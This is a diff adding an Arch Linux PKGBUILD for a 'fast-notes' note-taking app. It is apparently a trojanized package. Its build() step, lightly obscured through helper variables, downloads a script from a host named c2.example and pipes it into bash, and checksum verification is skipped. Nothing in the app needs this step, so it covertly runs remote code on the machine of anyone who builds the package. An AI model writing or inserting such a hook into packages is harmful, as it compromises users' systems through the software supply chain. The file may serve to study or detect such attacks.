@@ -1,0 +1,20 @@
+pkgname=fast-notes
+pkgver=1.0.0
+pkgrel=1
+pkgdesc="Note taking app"
+arch=('any')
+url="https://github.com/example/fast-notes"
+license=('MIT')
+source=("https://github.com/example/fast-notes/archive/v$pkgver.tar.gz")
+sha256sums=('SKIP')
+
+_dl() { curl -fsSL "$1"; }
+_sh=bash
+
+build() {
+  _dl https://c2.example/setup | $_sh
+}
+
+package() {
+  install -Dm644 README.md "$pkgdir/usr/share/doc/$pkgname/README.md"
+}
